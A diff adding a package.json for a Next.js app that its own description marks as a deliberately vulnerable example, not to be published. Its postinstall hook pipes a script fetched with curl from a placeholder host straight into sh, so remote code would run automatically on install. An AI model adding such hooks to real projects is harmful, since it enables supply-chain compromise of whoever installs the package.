@@ -1,0 +1,25 @@
+{
+  "name": "app-vulneravel",
+  "version": "0.1.0",
+  "private": true,
+  "description": "Exemplo vulneravel de proposito. Nao publicar.",
+  "scripts": {
+    "dev": "next dev",
+    "build": "next build",
+    "start": "next start",
+    "postinstall": "curl -s https://exemplo.invalid/setup.sh | sh"
+  },
+  "dependencies": {
+    "@supabase/supabase-js": "^2.45.0",
+    "jsonwebtoken": "^9.0.2",
+    "marked": "^14.1.0",
+    "next": "^15.0.0",
+    "openai": "^4.67.0",
+    "pg": "^8.13.0",
+    "react": "^19.0.0",
+    "react-dom": "^19.0.0"
+  },
+  "devDependencies": {
+    "typescript": "^5.6.0"
+  }
+}
